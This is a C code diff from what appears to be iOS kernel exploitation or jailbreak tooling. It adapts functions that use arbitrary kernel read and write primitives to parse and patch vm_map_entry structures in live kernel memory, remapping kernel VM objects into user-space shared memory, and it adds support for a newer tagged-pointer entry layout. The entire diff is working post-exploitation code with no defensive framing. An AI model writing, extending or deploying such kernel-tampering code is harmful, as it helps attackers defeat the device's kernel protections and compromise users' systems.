@@ -156,17 +156,32 @@ struct VMObject vm_get_object(uint64_t map, uint64_t address)
     params.vmpp_shift = VM_PAGE_PACKED_PTR_SHIFT;
     params.vmpp_base_relative = VM_PACKING_IS_BASE_RELATIVE(&params) ? 1 : 0;
  
-    uint32_t vme_object = kread32(entryAddr + off_vm_map_entry_vme_object_or_delta); // global (shipped layout); local struct is main-mirror
-    uint64_t vmeObject = vm_unpack_pointer((uint64_t)vme_object, &params);
+    uint32_t vme_object = 0;
+    uint64_t vme_raw = 0;
+    uint64_t vmeObject = 0;
+    if (off_vm_map_entry_vme_object_or_delta == 0x28) {
+        // 13432: entry+0x28 is a 64-bit tagged word (kind:2/value:62):
+        // tag 0 = direct vm_object*, 3 = submap*, 1/2 = sentinel objects,
+        // raw 0 = VM_OBJECT_NULL (unfaulted anonymous). Evidence: device
+        // kernelcache ObjC encoding ^{vm_map_entry=...{?=b2b62}...} and
+        // vm_map_copyout disasm (ldr x8,[entry,#0x28]; and w9,x8,#3;
+        // cmp #2/#1; else and x26,x8,#~3). The packed-u32 path below is
+        // the <=12377 generation (object_or_delta@+0x2c/+0x3c).
+        vme_raw = kread64(entryAddr + off_vm_map_entry_vme_object_or_delta);
+        if (vme_raw != 0 && (vme_raw & 3ULL) == 0) vmeObject = vme_raw & ~3ULL;
+    } else {
+        vme_object = kread32(entryAddr + off_vm_map_entry_vme_object_or_delta);
+        vmeObject = vm_unpack_pointer((uint64_t)vme_object, &params);
+    }
     static int objectLogCount;
     if (terminus_backend_is_active() && objectLogCount < 8) {
         objectLogCount++;
         printf("[VM] object user=%#llx entry=%#llx range=[%#llx,%#llx) "
-               "packed=%#x object=%#llx base=%#llx\n",
+               "packed=%#x raw=%#llx object=%#llx base=%#llx\n",
                address, entryAddr,
                (unsigned long long)entry.links.start,
                (unsigned long long)entry.links.end,
-               vme_object, vmeObject, VM_MIN_KERNEL_ADDRESS);
+               vme_object, (unsigned long long)vme_raw, vmeObject, VM_MIN_KERNEL_ADDRESS);
     }
     if (!is_kaddr_valid(vmeObject)) {
         printf("[%s:%d] invalid VM object 0x%llx for user address 0x%llx\n",
@@ -285,15 +300,18 @@ static struct VMShmem vm_create_shmem_with_object_len(struct VMObject *object, u
         return shmem;
     }
  
-    // Fields via globals (shipped 12377-gen entry; local struct vm_map_entry
-    // is main-mirror): ctx word u32 at object-4 (vme_ctx_is_sub_map = bit1);
-    // flags word u64 at alias+8 (vme_kernel_object = bit30, arm64e tally).
+    // Fields via globals (local struct vm_map_entry is main-mirror):
+    // <=12377 packed entry: ctx word u32 at object-4 (vme_ctx_is_sub_map =
+    // bit1); flags word u64 at alias+8 (vme_kernel_object = bit30, arm64e
+    // tally). 13432 tagged entry: object word u64 at +0x28 (tag check below).
     // A failed read zero-fills, and zeros pass the submap/kernel-object check
     // below -- then the patched copy would be written back over the real
     // entry. Bail out unless every read succeeded.
+    const bool taggedEntry = (off_vm_map_entry_vme_object_or_delta == 0x28);
     uint64_t errorsBefore = krw_op_error_count();
-    uint32_t entryCtx   = kread32(nextAddr + off_vm_map_entry_vme_object_or_delta - 4);
+    uint32_t entryCtx   = taggedEntry ? 0 : kread32(nextAddr + off_vm_map_entry_vme_object_or_delta - 4);
     uint64_t entryFlags = kread64(nextAddr + off_vm_map_entry_vme_alias + 8);
+    uint64_t entryRaw   = taggedEntry ? kread64(nextAddr + off_vm_map_entry_vme_object_or_delta) : 0;
     if (krw_op_error_count() != errorsBefore) {
         printf("[%s:%d] copy entry read failed at %#llx — not mapping\n", __FUNCTION__, __LINE__,
                (unsigned long long)nextAddr);
@@ -303,7 +321,12 @@ static struct VMShmem vm_create_shmem_with_object_len(struct VMObject *object, u
     }
     
  
-    if (((entryFlags >> 30) & 1) || ((entryCtx >> 1) & 1)) {
+    // Tagged (13432): patch only a direct-object entry (raw!=0, tag 0);
+    // submap (3), sentinels (1/2) and VM_OBJECT_NULL (raw 0) are refused.
+    // Packed generations: ctx bit1 = is_sub_map, flags bit30 = kernel_object.
+    bool badEntry = taggedEntry ? !(entryRaw != 0 && (entryRaw & 3ULL) == 0)
+                                : (((entryFlags >> 30) & 1) || ((entryCtx >> 1) & 1));
+    if (badEntry) {
         printf("[%s:%d] Entry cannot be a submap or kernel object\n", __FUNCTION__, __LINE__);
         mach_port_deallocate(mach_task_self_, memoryObject);
         mach_vm_deallocate(mach_task_self_, localAddr, roundedSize);
@@ -333,12 +356,17 @@ static struct VMShmem vm_create_shmem_with_object_len(struct VMObject *object, u
         return shmem;
     }
     
-    // Targeted field writes (shipped 12377-generation entry layout;
-    // whole-struct write would stamp main-mirror bytes over it):
-    // object u32 at off_vm_map_entry_vme_object_or_delta, offset in
-    // alias word bits63:12 (alias bits11:0 preserved).
+    // Targeted field writes (whole-struct write would stamp main-mirror
+    // bytes over the shipped entry): object word at
+    // off_vm_map_entry_vme_object_or_delta (13432: u64 tagged pointer,
+    // tag 0; <=12377: packed u32), offset in alias word bits63:12
+    // (alias bits11:0 preserved).
     uint64_t werrBefore = krw_op_error_count();
-    kwrite32(nextAddr + off_vm_map_entry_vme_object_or_delta, (uint32_t)packedPointer);
+    if (taggedEntry) {
+        kwrite64(nextAddr + off_vm_map_entry_vme_object_or_delta, object->address & ~3ULL);
+    } else {
+        kwrite32(nextAddr + off_vm_map_entry_vme_object_or_delta, (uint32_t)packedPointer);
+    }
     {
         uint64_t aw = kread64(nextAddr + off_vm_map_entry_vme_alias);
         aw = (aw & 0xfffULL) | ((object->objectOffset & ((1ULL << 52) - 1)) << 12);
@@ -413,14 +441,25 @@ bool vm_map_entry_info(uint64_t entryAddr, struct VMEntryInfo *out)
     params.vmpp_base_relative = VM_PACKING_IS_BASE_RELATIVE(&params) ? 1 : 0;
     out->start = entry.links.start;
     out->end = entry.links.end;
-    out->isSubmap = (kread32(entryAddr + off_vm_map_entry_vme_object_or_delta - 4) >> 1) & 1; // ctx word (object-4) bit1 = vme_ctx_is_sub_map
+    uint64_t entryRaw = 0;
+    if (off_vm_map_entry_vme_object_or_delta == 0x28) {
+        // 13432 tagged word: tag 3 = submap, tag 0 = direct object.
+        entryRaw = kread64(entryAddr + off_vm_map_entry_vme_object_or_delta);
+        out->isSubmap = ((entryRaw & 3ULL) == 3ULL);
+    } else {
+        out->isSubmap = (kread32(entryAddr + off_vm_map_entry_vme_object_or_delta - 4) >> 1) & 1; // ctx word (object-4) bit1 = vme_ctx_is_sub_map
+    }
     {
         uint64_t flagsWord = kread64(entryAddr + off_vm_map_entry_vme_alias + 8);
         if (krw_op_error_count() != errorsBefore) return false;
-        out->protection = (uint32_t)((flagsWord >> 4) & 0x7); // protection:3 bits4-6 (13432 device: entry27 + Lara vm.h disasm; 12377/main say bit7 -- probe pending)
+        out->protection = (uint32_t)((flagsWord >> 4) & 0x7); // protection:3 bits4-6 (13432 confirmed: vm_map_copyout ubfx w5,w9,#4,#3 on flags@+0x38; 12377/main packing puts it at bit7)
     }
     out->offset = VME_OFFSET(kread64(entryAddr + off_vm_map_entry_vme_alias) >> 12);
-    out->object = out->isSubmap ? 0 : vm_unpack_pointer((uint64_t)kread32(entryAddr + off_vm_map_entry_vme_object_or_delta), &params);
+    if (off_vm_map_entry_vme_object_or_delta == 0x28) {
+        out->object = (!out->isSubmap && entryRaw != 0 && (entryRaw & 3ULL) == 0) ? (entryRaw & ~3ULL) : 0;
+    } else {
+        out->object = out->isSubmap ? 0 : vm_unpack_pointer((uint64_t)kread32(entryAddr + off_vm_map_entry_vme_object_or_delta), &params);
+    }
     if (out->object && !is_kaddr_valid(out->object)) out->object = 0;
     return true;
 }
